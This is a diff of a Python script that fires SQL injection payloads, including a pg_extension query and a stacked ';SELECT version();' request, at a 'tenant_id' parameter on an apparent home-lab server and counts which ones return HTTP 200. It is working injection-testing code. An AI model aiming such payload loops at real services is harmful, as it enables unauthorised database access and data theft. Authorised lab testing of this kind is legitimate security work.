@@ -1,6 +1,9 @@
 #!/usr/bin env python3
 import os
 import time
+import requests
+from pprint import pprint
+
 
 print(os.ctermid())
 payloads = [
@@ -36,14 +39,35 @@ payloads = [
         "select extname, extversion from pg_extension",
         ]
 
+result_ctr = 0
+results_success = {}
+results_fail = {}
 
-
-for i in range(1):
+for i in range(10):
     for payload in payloads:
-        print("Request {}".format(payload))
-        inject = "curl -G --data-urlencode \"tenant_id={}\" http://compute.home.lab:5000/documents".format(payload)
-        os.system(inject)
-        time.sleep(1)
+        query_dict = {'tenant_id': payload }
+        r = requests.get("http://compute.home.lab:5000/documents", params=query_dict)
+        if r.status_code == 200:
+            results_success[result_ctr] = [ r.status_code, payload ]
+            print (r.status_code)
+        elif r.status_code != 200:
+            results_fail[result_ctr] = [r.status_code, payload ]
+            print (r.status_code)
+        result_ctr += 1
+
+pprint(results_success, sort_dicts=False)
+
+print("Requests Sent: {}".format(result_ctr))
+print("Requests that returned 200: {}".format(len(results_success)))
+print("Requests that return not 200: {}".format(len(results_fail)))
+
+
+#for i in range(1):
+#    for payload in payloads:
+#        print("Request {}".format(payload))
+#        inject = "curl -G --data-urlencode \"tenant_id={}\" http://compute.home.lab:5000/documents".format(payload)
+#        os.system(inject)
+#        time.sleep(.5)
 
 
 # curl "http://compute.home.lab:5000/documents?tenant_id=;SELECT%20version();"
